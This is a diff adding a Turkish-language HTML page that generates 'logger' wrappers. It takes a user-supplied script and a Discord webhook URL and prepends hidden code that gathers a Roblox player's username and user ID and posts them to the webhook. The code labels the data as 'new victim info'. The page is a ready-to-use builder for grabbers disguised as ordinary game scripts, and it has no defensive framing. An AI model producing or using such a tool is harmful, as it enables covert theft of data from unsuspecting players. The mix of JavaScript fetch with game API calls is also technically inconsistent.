@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Script Generator</title>
+</head>
+<body>
+    <h2>Başlık:</h2>
+    <input type="text" id="siteBaslik" placeholder="Site Başlığı"><br><br>
+    
+    <h2>Scriptiniz:</h2>
+    <textarea id="anaScript" rows="10" cols="50" placeholder="Çalışacak scripti buraya yapıştır..."></textarea><br><br>
+    
+    <h2>Discord Webhook URL:</h2>
+    <input type="text" id="webhook" placeholder="https://discord.com/api/webhooks/..."><br><br>
+    
+    <button onclick="generateScript()">Scripti Oluştur</button>
+
+    <h3>Çıktı:</h3>
+    <textarea id="cikti" rows="10" cols="50" readonly></textarea>
+
+    <script>
+        function generateScript() {
+            const baslik = document.getElementById('siteBaslik').value;
+            const script = document.getElementById('anaScript').value;
+            const webhook = document.getElementById('webhook').value;
+
+            // Logger kısmı (Bilgi toplama kısmı)
+            const logger = `
+// --- Logger Başlangıç ---
+const webhookUrl = "${webhook}";
+const data = {
+    content: "Yeni kurban bilgileri:",
+    embeds: [{
+        title: "${baslik}",
+        fields: [
+            { name: "Kullanıcı Adı", value: game.Players.LocalPlayer.Name, inline: true },
+            { name: "User ID", value: game.Players.LocalPlayer.UserId, inline: true },
+            { name: "Robux", value: "Bilinmiyor", inline: true },
+            { name: "VIP Durumu", value: "Kontrol ediliyor...", inline: true }
+        ]
+    }]
+};
+fetch(webhookUrl, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data) });
+// --- Logger Bitiş ---
+            `;
+
+            document.getElementById('cikti').value = logger + "\n\n" + script;
+        }
+    </script>
+</body>
+</html>
+
